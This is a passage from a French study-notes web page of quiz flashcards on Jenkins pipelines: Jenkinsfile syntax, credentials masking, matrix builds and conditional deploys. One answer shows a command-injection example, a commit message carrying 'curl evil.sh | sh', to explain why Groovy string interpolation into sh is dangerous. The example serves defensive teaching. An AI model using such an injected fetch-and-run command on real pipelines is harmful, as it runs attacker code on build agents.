+<p>Réponses de cette partie : cours <a href="../../10---ci-cd/cours/qualité-du-code---sonarqube" class="internal internal-link" data-slug="10---ci-cd/cours/qualité-du-code---sonarqube">Qualité du code - SonarQube</a> ; quiz d’Alexandre (2026-11-25, 17 questions) fusionné ici sans doublon. Cartes tirées des exercices : <span class="non-publiee" title="Note non publiée sur ce site">Flashcards CI-CD > Qualité du code : SonarCloud CovidTracker (scan local)</span> et <span class="non-publiee" title="Note non publiée sur ce site">Flashcards CI-CD > Qualité du code : SonarCloud en pipeline (RealWorld Bank jour 4)</span>.</p>
+</div></div></div>
+<div class="el-h2"><h2 id="11-jenkins" data-heading="11. Jenkins"><span class="heading-collapse-indicator collapse-indicator collapse-icon" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon right-triangle"><path d="M3 8L12 17L21 8"></path></svg></span>11. Jenkins<a role="anchor" aria-hidden="true" tabindex="-1" data-no-popover href="#11-jenkins" class="internal internal-link"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></a></h2></div>
+<div class="el-p"><p>Quel est le rôle principal de Jenkins ?<br/>
+?<br/>
+Un <strong>serveur d’automatisation CI/CD</strong> open source et <strong>auto-hébergé</strong> : il exécute automatiquement des étapes (tests, build, déploiement) quand le code change. Contrairement à GitLab CI, il n’est <strong>pas intégré</strong> à la forge : on le relie soi-même au dépôt (scan périodique ou webhook).</p></div>
+<div class="el-p"><p>Quel fichier Jenkins lit-il pour exécuter un pipeline ?<br/>
+?<br/>
+Le <strong><code>Jenkinsfile</code></strong>, versionné avec le code. Jenkins le lit d’abord sur le contrôleur (<code>Obtained Jenkinsfile from &lt;sha></code>), puis l’exécute sur un agent.</p></div>
+<div class="el-p"><p>Quelle syntaxe utilise-t-on pour écrire un Jenkinsfile dans ce cours ?<br/>
+?<br/>
+La <strong>syntaxe déclarative</strong> de Jenkins, écrite en <strong>Groovy</strong> : <code>pipeline { agent … stages { stage { steps { … } } } post { … } }</code>. L’autre forme, <strong>scriptée</strong> (<code>node { … }</code>), est plus ancienne et plus libre ; du Groovy libre reste possible dans un bloc <code>script { }</code>.</p></div>
+<div class="el-p"><p>Quel step exécute une commande dans le terminal de l’agent ?<br/>
+?<br/>
+<strong><code>sh</code></strong> (<code>bat</code> sous Windows). Chaque <code>sh</code> lance un <strong>nouveau shell</strong> (<code>/bin/sh -xe</code>) : un <code>cd</code>, un <code>export</code> ou un <code>. .venv/bin/activate</code> est perdu au <code>sh</code> suivant. À ne pas confondre avec le step <strong><code>echo</code></strong> de Jenkins, qui écrit dans la console sans lancer de shell.</p></div>
+<div class="el-p"><p>Quelle est la différence entre un stage et un step ?<br/>
+?<br/>
+Un <strong>stage</strong> est une grande étape nommée (Install, Test, Deploy), affichée comme une case dans la vue des stages ; il regroupe des <strong>steps</strong>, les actions précises (<code>sh 'pytest'</code>, <code>echo</code>, <code>junit</code>). C’est le stage qui passe au vert, au rouge ou au gris.</p></div>
+<div class="el-p"><p>Où faut-il placer le fichier Jenkinsfile ?<br/>
+?<br/>
+À la <strong>racine du dépôt</strong>, nommé exactement <strong><code>Jenkinsfile</code></strong> (J majuscule, sans extension) : c’est le <em>Script Path</em> par défaut. Sinon, le Multibranch ignore la branche sans erreur.</p></div>
+<div class="el-p"><p>Quelle fonction utilise un secret sans le révéler dans les logs ?<br/>
+?<br/>
+Le step <strong><code>withCredentials</code></strong> : il injecte le secret dans une variable d’environnement <strong>le temps du bloc</strong> et le remplace par <code>****</code> dans les logs. Limite : seule la <strong>chaîne exacte</strong> est masquée ; un secret encodé (base64) ou découpé sort en clair.</p></div>
+<div class="el-p"><p>Comment withCredentials retrouve-t-il le secret à utiliser ?<br/>
+?<br/>
+Par l’<strong>ID du credential</strong> (<code>credentialsId: 'gitlab-token'</code>), créé dans Jenkins, de préférence dans le <strong>stockage du projet</strong> (pas le stockage global). Le Jenkinsfile ne contient que cet ID, jamais la valeur.</p></div>
+<div class="el-p"><p>Quel step conserve un fichier produit par le build pour le télécharger ensuite ?<br/>
+?<br/>
+<strong><code>archiveArtifacts</code></strong> (<code>artifacts: 'report.xml', fingerprint: true</code>) : le fichier apparaît dans <em>Build Artifacts</em> sur la page du build. <code>allowEmptyArchive: true</code> évite une seconde erreur si le fichier n’a pas été créé.</p></div>
+<div class="el-p"><p>Quel type de projet Jenkins détecte automatiquement les branches qui contiennent un Jenkinsfile ?<br/>
+?<br/>
+Le <strong>Multibranch Pipeline</strong> : il scanne le dépôt et crée <strong>un job par branche</strong> contenant un <code>Jenkinsfile</code>. Il ne construit que le <strong>dernier commit</strong> de chaque branche au moment du scan, et il fournit <code>BRANCH_NAME</code>.</p></div>
+<div class="el-p"><p>Quel bloc limite l’exécution du stage Deploy à la branche main ?<br/>
+?<br/>
+<strong><code>when { branch 'main' }</code></strong>, placé dans le stage <strong>avant</strong> <code>steps</code>. Ailleurs, le stage est grisé (<code>Stage &quot;Deploy&quot; skipped due to when conditional</code>) et le build reste <strong>SUCCESS</strong>. Il lit <code>BRANCH_NAME</code> : il ne marche qu’en Multibranch.</p></div>
+<div class="el-p"><p>Où placer junit pour publier le rapport de tests même quand un test échoue ?<br/>
+?<br/>
+Dans <strong><code>post { always { … } }</code></strong>, après <code>stages</code> : un test en échec fait échouer le <code>sh</code> et arrête les stages, mais <code>post</code> s’exécute quand même. Avec <code>allowEmptyResults: true</code> pour ne pas ajouter d’erreur si <code>report.xml</code> n’existe pas.</p></div>
+<div class="el-p"><p>Pourquoi écrire la commande sh entre guillemets simples quand elle utilise un secret ?<br/>
+?<br/>
+Avec <code>'…$TOKEN…'</code>, c’est <strong>le shell</strong> qui lit la variable au moment de l’exécution. Avec <code>&quot;…${TOKEN}…&quot;</code>, <strong>Groovy</strong> remplace d’abord la variable : le secret est écrit <strong>en clair dans la commande</strong> envoyée à l’agent, et Jenkins affiche un avertissement (<em>Groovy String interpolation</em>).</p></div>
+<div class="el-p"><p>Dans quel stockage créer un credential Jenkins sur un serveur partagé, et comment le reconnaître ?<br/>
+?<br/>
+Dans le stockage <strong>du dossier du projet</strong> : <em>Credentials</em> du projet → <em>Add Credentials</em> → l’entrée sous l’en-tête <strong>« <code>&lt;projet></code> » Folder</strong>. Pas celle sous <strong>System</strong> (visible par tous les projets du serveur), ni la page <em>Identifiants</em> du <strong>profil</strong> (stockage utilisateur, que les pipelines ne consultent pas). La ligne créée affiche <code>&lt;projet> - Global - &lt;description></code>.</p></div>
+<div class="el-p"><p>Que fait <code>string(credentialsId: 'gitlab-token', variable: 'TOKEN')</code> dans <code>withCredentials</code>, et pourquoi <code>sh '…$TOKEN…'</code> ?<br/>
+?<br/>
+Il injecte un credential <em>Secret text</em> dans la variable d’environnement <code>TOKEN</code> <strong>le temps du bloc</strong>, et la console remplace sa valeur par <code>****</code>. Les guillemets simples laissent le <strong>shell</strong> lire <code>$TOKEN</code> : le secret n’est jamais écrit dans le script par Groovy. Il reste visible dans <code>ps</code> s’il est passé en <strong>argument</strong> d’une commande.</p></div>
+<div class="el-p"><p>Quelle différence entre <code>matrix</code> et <code>parallel</code> ?<br/>
+?<br/>
+<code>matrix</code> <strong>génère</strong> une branche par combinaison des axes (le même stage avec des paramètres différents ; <code>excludes</code> retire des combinaisons) ; <code>parallel</code> liste à la main des stages <strong>différents</strong>. Jenkins traduit d’ailleurs <code>matrix</code> en <code>parallel</code> (console : <code>[Pipeline] parallel</code>, une <code>Branch: Matrix - …</code> par cellule).</p></div>
+<div class="el-p"><p>Avec deux axes de 3 valeurs et un <code>exclude</code> (<code>NAVIGATEUR</code> = <code>safari</code>, <code>OS</code> en <code>notValues 'macos'</code>), combien de branches ?<br/>
+?<br/>
+<strong>7</strong> : 3 × 3 = 9 combinaisons, moins <code>safari/linux</code> et <code>safari/windows</code>. Un <code>exclude</code> retire les cellules qui remplissent <strong>toutes</strong> ses conditions ; <code>notValues</code> = « toute autre valeur que ».</p></div>
+<div class="el-p"><p>Combien d’exécuteurs occupe une matrice de 7 cellules avec <code>agent any</code> en tête du pipeline ?<br/>
+?<br/>
+<strong>Un seul</strong> : les 7 branches partagent la place réservée en tête <strong>et le même workspace</strong> (attention aux fichiers de sortie communs). Chaque cellule ne prend sa propre place que si elle déclare son propre <code>agent</code>. Le programme Groovy, lui, tourne dans un <strong>exécuteur léger</strong> sur le contrôleur.</p></div>
+<div class="el-p"><p>Comment partager entre stages une valeur calculée pendant le build ?<br/>
+?<br/>
+Dans un bloc <code>script</code> : <code>env.COMMIT_MSG = sh(script: 'git log -1 --pretty=%B', returnStdout: true).trim()</code>. <code>returnStdout</code> renvoie la sortie au lieu de l’afficher, <code>.trim()</code> retire le <code>\n</code>. Ne pas déclarer la variable dans <code>environment { }</code> : ce bloc est prioritaire et l’affectation serait ignorée sans erreur.</p></div>
+<div class="el-p"><p>Pourquoi <em>Build with Parameters</em> n’apparaît-il qu’après un premier build, et quelle valeur prend un build lancé par le scan ?<br/>
+?<br/>
+<code>parameters</code> est une propriété du <strong>job</strong> : Jenkins ne la connaît qu’après avoir lu le <code>Jenkinsfile</code> lors d’un premier build (qui tourne avec les valeurs par défaut). Un build lancé par le <strong>scan</strong> prend <strong>toujours la valeur par défaut</strong> ; seul un build lancé à la main prend la valeur saisie.</p></div>
+<div class="el-p"><p>Pourquoi ne jamais écrire <code>sh &quot;echo ${env.COMMIT_MSG}&quot;</code> ?<br/>
+?<br/>
+Groovy colle le message <strong>dans la commande</strong> shell : un commit nommé <code>x&quot;; curl evil.sh | sh; &quot;</code> s’exécuterait sur l’agent (<strong>injection de commande</strong>). Écrire <code>sh 'echo &quot;$COMMIT_MSG&quot;'</code> (le shell lit la variable comme une donnée) ; le step Groovy <code>echo &quot;…${env.COMMIT_MSG}&quot;</code>, lui, ne lance pas de shell.</p></div>
+<div class="el-div"><div class="callout note" data-callout="note"><div class="callout-title"><div class="callout-icon"></div><div class="callout-title-inner">Source</div></div><div class="callout-content">
+<p>Réponses de cette partie : cours <a href="../../10---ci-cd/cours/jenkins" class="internal internal-link" data-slug="10---ci-cd/cours/jenkins">Jenkins</a> ; 8 questions ajoutées le 2026-11-28 pour les exercices token, <code>matrix</code>/<code>parallel</code> et déploiement conditionnel (<span class="non-publiee" title="Note non publiée sur ce site">Journal des exercices CI-CD > 14. Jenkins</span>) ; quiz d’Alexandre (2026-11-26, 13 questions), réponses complétées avec les constats des exercices (<em>mister-leroy</em>, <em>basic-flask</em> : <a href="../../10---ci-cd/récap/_recap-ci-cd#14-jenkins" class="internal internal-link alias" data-slug="10---ci-cd/récap/_recap-ci-cd">_Recap CI-CD > 14. Jenkins</a>). Flashcards d’exercices Jenkins à faire en fin de série.</p>
+</div></div></div></div></article><hr/><div class="page-footer"><ul class="tags" data-quartz-plugin="tag-list" data-quartz-component="TagList"><li><a href="../../tags/la-capsule" class="internal tag-link">la-capsule</a></li><li><a href="../../tags/devops" class="internal tag-link">devops</a></li><li><a href="../../tags/cicd" class="internal tag-link">cicd</a></li><li><a href="../../tags/quizz" class="internal tag-link">quizz</a></li><li><a href="../../tags/revision" class="internal tag-link">revision</a></li><li><a href="../../tags/cypress" class="internal tag-link">cypress</a></li><li><a href="../../tags/gitlab" class="internal tag-link">gitlab</a></li><li><a href="../../tags/cd" class="internal tag-link">cd</a></li><li><a href="../../tags/vercel" class="internal tag-link">vercel</a></li><li><a href="../../tags/locust" class="internal tag-link">locust</a></li><li><a href="../../tags/sonarqube" class="internal tag-link">sonarqube</a></li><li><a href="../../tags/jenkins" class="internal tag-link">jenkins</a></li><li><a href="../../tags/qualite-code" class="internal tag-link">qualite-code</a></li><li><a href="../../tags/jira" class="internal tag-link">jira</a></li><li><a href="../../tags/ticketing" class="internal tag-link">ticketing</a></li></ul></div></main><aside class="right sidebar" data-sidebar-mode="fit"><div class="graph" data-quartz-plugin="graph" data-quartz-component="Graph"><h3>Vue graphique</h3><div class="graph-outer"><div class="graph-container" data-cfg="{&quot;drag&quot;:true,&quot;zoom&quot;:true,&quot;depth&quot;:1,&quot;scale&quot;:1.1,&quot;repelForce&quot;:0.5,&quot;centerForce&quot;:0.3,&quot;linkDistance&quot;:30,&quot;fontSize&quot;:0.6,&quot;opacityScale&quot;:1,&quot;showTags&quot;:true,&quot;removeTags&quot;:[],&quot;focusOnHover&quot;:false,&quot;enableRadial&quot;:false}"></div><button class="global-graph-icon" aria-label="Global Graph"><svg version="1.1" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" x="0px" y="0px" viewBox="0 0 55 55" fill="currentColor" xml:space="preserve"><path d="M49,0c-3.309,0-6,2.691-6,6c0,1.035,0.263,2.009,0.726,2.86l-9.829,9.829C32.542,17.634,30.846,17,29,17
+                s-3.542,0.634-4.898,1.688l-7.669-7.669C16.785,10.424,17,9.74,17,9c0-2.206-1.794-4-4-4S9,6.794,9,9s1.794,4,4,4
+                c0.74,0,1.424-0.215,2.019-0.567l7.669,7.669C21.634,21.458,21,23.154,21,25s0.634,3.542,1.688,4.897L10.024,42.562
+                C8.958,41.595,7.549,41,6,41c-3.309,0-6,2.691-6,6s2.691,6,6,6s6-2.691,6-6c0-1.035-0.263-2.009-0.726-2.86l12.829-12.829
+                c1.106,0.86,2.44,1.436,3.898,1.619v10.16c-2.833,0.478-5,2.942-5,5.91c0,3.309,2.691,6,6,6s6-2.691,6-6c0-2.967-2.167-5.431-5-5.91
+                v-10.16c1.458-0.183,2.792-0.759,3.898-1.619l7.669,7.669C41.215,39.576,41,40.26,41,41c0,2.206,1.794,4,4,4s4-1.794,4-4
+                s-1.794-4-4-4c-0.74,0-1.424,0.215-2.019,0.567l-7.669-7.669C36.366,28.542,37,26.846,37,25s-0.634-3.542-1.688-4.897l9.665-9.665
+                C46.042,11.405,47.451,12,49,12c3.309,0,6-2.691,6-6S52.309,0,49,0z M11,9c0-1.103,0.897-2,2-2s2,0.897,2,2s-0.897,2-2,2
+                S11,10.103,11,9z M6,51c-2.206,0-4-1.794-4-4s1.794-4,4-4s4,1.794,4,4S8.206,51,6,51z M33,49c0,2.206-1.794,4-4,4s-4-1.794-4-4
+                s1.794-4,4-4S33,46.794,33,49z M29,31c-3.309,0-6-2.691-6-6s2.691-6,6-6s6,2.691,6,6S32.309,31,29,31z M47,41c0,1.103-0.897,2-2,2
+                s-2-0.897-2-2s0.897-2,2-2S47,39.897,47,41z M49,10c-2.206,0-4-1.794-4-4s1.794-4,4-4s4,1.794,4,4S51.206,10,49,10z"></path></svg></button></div><div class="global-graph-outer"><div class="global-graph-container" data-cfg="{&quot;drag&quot;:true,&quot;zoom&quot;:true,&quot;depth&quot;:-1,&quot;scale&quot;:0.9,&quot;repelForce&quot;:0.5,&quot;centerForce&quot;:0.2,&quot;linkDistance&quot;:30,&quot;fontSize&quot;:0.6,&quot;opacityScale&quot;:1,&quot;showTags&quot;:true,&quot;removeTags&quot;:[],&quot;focusOnHover&quot;:true,&quot;enableRadial&quot;:true}"></div></div></div><div class="toc" data-quartz-plugin="table-of-contents" data-quartz-component="TableOfContents"><button type="button" class="toc-header" aria-controls="toc-list-0" aria-expanded="true"><h3>Table des matières</h3><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="fold"><polyline points="6 9 12 15 18 9"></polyline></svg></button><ul class="toc-content overflow" id="toc-list-0"><li class="depth-0"><a href="#sommaire" data-for="sommaire">Sommaire</a></li><li class="depth-0"><a href="#schémas-à-retenir" data-for="schémas-à-retenir">Schémas à retenir</a></li><li class="depth-1"><a href="#ci-vs-cd" data-for="ci-vs-cd">CI vs CD</a></li><li class="depth-1"><a href="#environnements-et-mise-en-production" data-for="environnements-et-mise-en-production">Environnements et mise en production</a></li><li class="depth-1"><a href="#la-pyramide-des-tests" data-for="la-pyramide-des-tests">La pyramide des tests</a></li><li class="depth-1"><a href="#un-pipeline-gitlab" data-for="un-pipeline-gitlab">Un pipeline GitLab</a></li><li class="depth-1"><a href="#le-pipeline-dexemple-du-quick-start-gitlab" data-for="le-pipeline-dexemple-du-quick-start-gitlab">Le pipeline d’exemple du quick start GitLab</a></li><li class="depth-1"><a href="#cypress-dans-un-pipeline" data-for="cypress-dans-un-pipeline">Cypress dans un pipeline</a></li><li class="depth-1"><a href="#du-commit-à-la-merge-request" data-for="du-commit-à-la-merge-request">Du commit à la merge request</a></li><li class="depth-0"><a href="#1-ci-et-cd" data-for="1-ci-et-cd">1. CI et CD</a></li><li class="depth-0"><a href="#2-gitlab-ci" data-for="2-gitlab-ci">2. GitLab CI</a></li><li class="depth-0"><a href="#3-les-tests-dans-un-pipeline" data-for="3-les-tests-dans-un-pipeline">3. Les tests dans un pipeline</a></li><li class="depth-0"><a href="#4-jest-et-tdd" data-for="4-jest-et-tdd">4. Jest et TDD</a></li><li class="depth-0"><a href="#5-cypress" data-for="5-cypress">5. Cypress</a></li><li class="depth-0"><a href="#6-git-et-gitlab-flow" data-for="6-git-et-gitlab-flow">6. Git et GitLab Flow</a></li><li class="depth-0"><a href="#7-jira-et-ticketing" data-for="7-jira-et-ticketing">7. Jira et ticketing</a></li><li class="depth-0"><a href="#8-déploiement-continu-cd" data-for="8-déploiement-continu-cd">8. Déploiement continu (CD)</a></li><li class="depth-0"><a href="#9-tests-de-charge-locust" data-for="9-tests-de-charge-locust">9. Tests de charge (Locust)</a></li><li class="depth-0"><a href="#10-qualité-du-code-sonarqube" data-for="10-qualité-du-code-sonarqube">10. Qualité du code (SonarQube)</a></li><li class="depth-0"><a href="#11-jenkins" data-for="11-jenkins">11. Jenkins</a></li><li class="overflow-end"></li></ul></div><div class="backlinks" data-quartz-plugin="backlinks" data-quartz-component="Backlinks"><h3>Liens retour</h3><ul id="backlinks-list-0" class="overflow"><li><a href="../../09---gestion-de-projet--and--agile/récap/jira---ticketing--and--intégration-gitlab" class="internal">Jira — Ticketing &amp; Intégration GitLab</a></li><li><a href="../../10---ci-cd/cours/jenkins" class="internal">Jenkins</a></li><li><a href="../../10---ci-cd/cours/tests-de-charge---locust" class="internal">Tests de charge — Locust</a></li><li><a href="../../10---ci-cd/récap/_recap-ci-cd" class="internal">CI/CD — Récap global (GitLab CI, Azure DevOps, Jest &amp; Cypress, CD GitLab Pages &amp; Vercel, tests de charge, SonarQube, Jenkins)</a></li><li><a href="../../10---ci-cd/" class="internal">10 · CI-CD</a></li><li><a href="../../galerie-des-schémas" class="internal">Galerie des schémas</a></li><li class="overflow-end"></li></ul></div></aside><footer class data-quartz-plugin="footer" data-quartz-component="Footer"><p>Créé avec <a href="https://quartz.jzhao.xyz/">Quartz v5.5.0</a> © 2026</p><ul></ul></footer></div></div></body><script src="../../static/resource-after-b1b2a1d2.js" type="application/javascript" data-persist="true"></script><script src="../../static/resource-after-7bb72404.js" type="application/javascript" data-persist="true"></script><script src="../../static/resource-after-8b336f9a.js" type="application/javascript" data-persist="true"></script><script src="../../static/resource-after-839fec2f.js" type="application/javascript" data-persist="true"></script><script src="../../static/resource-after-c74fce4e.js" type="module" data-persist="true"></script><script src="../../static/resource-after-cc8043e9.js" type="application/javascript" data-persist="true"></script><script src="../../postscript-ad6b1ab9.js" type="module" data-persist="true"></script></html>
